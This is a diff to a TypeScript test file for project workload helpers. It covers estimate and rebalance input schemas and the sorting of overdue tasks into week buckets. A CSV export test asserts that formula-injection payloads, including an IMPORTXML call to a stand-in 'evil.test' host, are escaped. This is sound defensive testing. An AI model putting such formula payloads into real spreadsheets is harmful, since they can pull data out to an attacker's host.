@@ -14,6 +14,7 @@ import {
 import {
   buildWorkloadCsv,
   buildWorkloadWeekBuckets,
+  classifyWorkloadTaskSchedule,
   computeOverloadState,
   isoWeekInfo,
   isoWeekStart,
@@ -119,13 +120,44 @@ describe('projects workload pure helpers & contracts (#5461)', () => {
       taskId: tid,
       estimatedMinutes: 15,
     });
+    expect(
+      zProjectTaskSetEstimateInput.parse({
+        projectId: pid,
+        taskId: tid,
+        estimatedMinutes: 30,
+        expectedEstimatedMinutes: null,
+      }),
+    ).toEqual({
+      projectId: pid,
+      taskId: tid,
+      estimatedMinutes: 30,
+      expectedEstimatedMinutes: null,
+    });
+    expect(() =>
+      zProjectTaskSetEstimateInput.parse({
+        projectId: pid,
+        taskId: tid,
+        estimatedMinutes: 30,
+        expectedEstimatedMinutes: 14,
+      }),
+    ).toThrow();
     expect(() => zProjectTaskSetEstimateInput.parse({ projectId: pid, taskId: tid, estimatedMinutes: 14 })).toThrow();
     expect(() => zProjectTaskSetEstimateInput.parse({ projectId: pid, taskId: tid, estimatedMinutes: 60001 })).toThrow();
 
     expect(() => zProjectWorkloadRebalanceInput.parse({ projectId: pid, taskId: tid })).toThrow();
     expect(
-      zProjectWorkloadRebalanceInput.parse({ projectId: pid, taskId: tid, assigneePositionId: null }),
-    ).toEqual({ projectId: pid, taskId: tid, assigneePositionId: null });
+      zProjectWorkloadRebalanceInput.parse({
+        projectId: pid,
+        taskId: tid,
+        assigneePositionId: null,
+        expectedEstimatedMinutes: 120,
+      }),
+    ).toEqual({
+      projectId: pid,
+      taskId: tid,
+      assigneePositionId: null,
+      expectedEstimatedMinutes: 120,
+    });
 
     expect(zProjectWorkloadRebalanceAssistInput.parse({})).toEqual({
       horizon: '2w',
@@ -289,5 +321,41 @@ describe('projects workload pure helpers & contracts (#5461)', () => {
     expect(exported.csv).toContain("'+SUM(A1:A2)");
     expect(exported.csv).toContain('"\'@IMPORTXML(""https://evil.test""); -1+1, ""quote"""');
     expect(exported.csv).toContain("'\t=2+2");
+  });
+
+  it('keeps mid-week overdue tasks in both overdue and current-week capacity buckets (#5771)', () => {
+    const today = '2026-12-03';
+    const startDate = '2026-11-30';
+    const endDate = '2026-12-13';
+
+    // Due earlier in the current ISO week: overdue AND counted in current week load.
+    expect(classifyWorkloadTaskSchedule('2026-12-01', today, startDate, endDate)).toEqual({
+      isOverdue: true,
+      inWindow: true,
+      weekKey: '2026-11-30',
+    });
+    // Due in a prior week before window start: overdue only, not counted in future week buckets.
+    expect(classifyWorkloadTaskSchedule('2026-11-28', today, startDate, endDate)).toEqual({
+      isOverdue: true,
+      inWindow: false,
+      weekKey: null,
+    });
+    // Due today or later in window: not overdue, counted in its ISO week bucket.
+    expect(classifyWorkloadTaskSchedule('2026-12-03', today, startDate, endDate)).toEqual({
+      isOverdue: false,
+      inWindow: true,
+      weekKey: '2026-11-30',
+    });
+    // Unscheduled or after window end.
+    expect(classifyWorkloadTaskSchedule(null, today, startDate, endDate)).toEqual({
+      isOverdue: false,
+      inWindow: false,
+      weekKey: null,
+    });
+    expect(classifyWorkloadTaskSchedule('2026-12-20', today, startDate, endDate)).toEqual({
+      isOverdue: false,
+      inWindow: false,
+      weekKey: null,
+    });
   });
 });
